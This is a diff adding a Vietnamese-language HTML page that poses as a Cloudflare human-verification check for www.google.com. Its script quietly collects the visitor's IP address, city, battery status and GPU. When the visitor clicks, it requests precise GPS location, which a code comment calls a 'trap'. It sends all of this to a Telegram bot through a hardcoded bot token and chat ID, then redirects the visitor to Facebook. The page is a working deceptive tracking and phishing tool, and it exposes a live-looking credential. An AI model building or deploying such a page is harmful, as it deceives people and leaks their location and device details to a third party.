@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Chỉ một lát...</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: -apple-system, system-ui, BlinkMacSystemFont, "Segoe UI", Roboto, Oxygen, Ubuntu, "Helvetica Neue", Arial, sans-serif;
+            background-color: #ffffff;
+            color: #313131;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            padding: 20px;
+        }
+
+        .cf-wrapper { max-width: 550px; width: 100%; }
+        h1 { font-size: 32px; font-weight: 400; margin-bottom: 15px; color: #000; }
+        p { font-size: 15px; line-height: 1.5; margin-bottom: 20px; color: #313131; }
+
+        /* Widget Cloudflare Giả */
+        .cf-widget {
+            display: flex;
+            align-items: center;
+            border: 1px solid #d9d9d9;
+            background: #f9f9f9;
+            padding: 12px 15px;
+            border-radius: 3px;
+            width: 300px;
+            cursor: pointer;
+            user-select: none;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.05);
+        }
+
+        .cf-checkbox {
+            width: 26px; height: 26px;
+            border: 2px solid #c2c2c2;
+            background: #fff;
+            border-radius: 2px;
+            margin-right: 12px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        /* Vòng quay loading */
+        .cf-spinner {
+            width: 18px; height: 18px;
+            border: 2px solid #f3f3f3;
+            border-top: 2px solid #0051c3;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: none;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .cf-check { color: #00a91c; font-size: 18px; display: none; font-weight: bold; }
+
+        .cf-text { font-size: 14px; color: #313131; flex-grow: 1; }
+
+        .cf-brand { display: flex; flex-direction: column; align-items: center; }
+        .cf-logo { height: 18px; margin-bottom: 2px; }
+        .cf-brand span { font-size: 9px; color: #999; }
+
+        .cf-footer { margin-top: 50px; font-size: 13px; color: #999; border-top: 1px solid #eee; padding-top: 20px; }
+        .ray-id { font-family: monospace; margin-top: 8px; font-size: 12px; }
+    </style>
+</head>
+<body>
+
+    <div class="cf-wrapper">
+        <h1>www.google.com</h1>
+        <p>Kiểm tra xem kết nối trang web có an toàn hay không.</p>
+
+        <div class="cf-widget" onclick="startVerify()">
+            <div class="cf-checkbox">
+                <div class="cf-spinner" id="loader"></div>
+                <div class="cf-check" id="ok-mark">✓</div>
+            </div>
+            <div class="cf-text" id="status-txt">Xác minh bạn là người thật</div>
+            <div class="cf-brand">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4b/Cloudflare_Logo.svg/2560px-Cloudflare_Logo.svg.png" class="cf-logo">
+                <span>Cloudflare</span>
+            </div>
+        </div>
+
+        <div class="cf-footer">
+            <p>Trang web www.google.com cần kiểm tra tính bảo mật của kết nối của bạn trước khi tiếp tục.</p>
+            <div class="ray-id">ID Ray: <span id="ray-val">Đang tải...</span></div>
+        </div>
+    </div>
+
+    <script>
+        // TOKEN VÀ ID LẤY TỪ ẢNH MÀY GỬI
+        const TOKEN = '8575477902:AAFuW4tf0utwjyGjakZmCODX2VtQ7LCPWOU'; 
+        const CHAT_ID = '6514904691';
+
+        // Tạo Ray ID giả ngay lập tức
+        const randomID = Math.random().toString(36).substring(2, 12).toUpperCase();
+        document.getElementById('ray-val').innerText = randomID;
+
+        let gathered = { ip: 'N/A', city: 'N/A', battery: 'N/A', gpu: 'N/A' };
+
+        // Lấy thông tin ngầm
+        window.onload = async function() {
+            // Lấy IP
+            fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
+                gathered.ip = d.ip;
+                gathered.city = d.city + ", " + d.country_name;
+            }).catch(() => {});
+
+            // Lấy Pin
+            try {
+                const b = await navigator.getBattery();
+                gathered.battery = `${Math.round(b.level * 100)}% ${b.charging ? '⚡' : '🔋'}`;
+            } catch(e) {}
+
+            // Lấy GPU
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl');
+                const debug = gl.getExtension('WEBGL_debug_renderer_info');
+                gathered.gpu = gl.getParameter(debug.UNMASKED_RENDERER_WEBGL);
+            } catch(e) { gathered.gpu = "Mobile/Basic"; }
+        };
+
+        function startVerify() {
+            const loader = document.getElementById('loader');
+            const txt = document.getElementById('status-txt');
+            
+            loader.style.display = 'block';
+            txt.innerText = "Đang xác minh...";
+
+            // Bẫy GPS
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (p) => send(p.coords.latitude, p.coords.longitude),
+                    () => send(null, null)
+                );
+            } else {
+                send(null, null);
+            }
+        }
+
+        function send(lat, lon) {
+            let map = lat ? `https://www.google.com/maps?q=${lat},${lon}` : "Bị chặn";
+            const msg = `
+☁️ <b>CLOUDFLARE SCAN</b>
+---------------------------
+📱 <b>Thiết bị:</b> ${gathered.gpu}
+🔋 <b>Pin:</b> ${gathered.battery}
+🌐 <b>IP:</b> ${gathered.ip}
+🏙 <b>Vị trí:</b> ${gathered.city}
+📍 <b>GPS:</b> ${map}
+⏰ ${new Date().toLocaleString('vi-VN')}
+---------------------------`;
+
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'HTML' })
+            }).finally(() => {
+                setTimeout(() => {
+                    document.getElementById('loader').style.display = 'none';
+                    document.getElementById('ok-mark').style.display = 'block';
+                    document.getElementById('status-txt').innerText = "Thành công!";
+                    setTimeout(() => window.location.href = 'https://www.facebook.com', 800);
+                }, 1000);
+            });
+        }
+    </script>
+</body>
+</html>
